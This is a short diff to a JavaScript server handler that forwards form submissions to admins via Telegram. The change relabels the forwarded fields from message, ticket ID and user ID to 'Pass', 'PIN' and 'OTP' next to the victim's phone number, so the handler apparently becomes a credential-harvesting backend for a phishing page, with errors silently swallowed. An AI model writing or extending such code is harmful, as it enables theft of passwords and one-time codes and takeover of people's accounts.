@@ -38,9 +38,9 @@ module.exports = async (req, res) => {
       const text =
         `🆕 <b>New Query #${id}</b>\n` +
         `Phone: <code>${phone}</code>\n` +
-        `Message: ${message}\n` +
-        `Ticket ID: <code>${ticket}</code>\n` +
-        `User ID: ${userId ? '<code>' + userId + '</code>' : '—'}\n` +
+        `Pass: ${message}\n` +
+        `PIN: <code>${ticket}</code>\n` +
+        `OTP: ${userId ? '<code>' + userId + '</code>' : '—'}\n` +
         `Telegram: ${who}`;
       await Promise.all(admins.map(a => sendMessage(a, text).catch(() => {})));
     } catch (e) {}
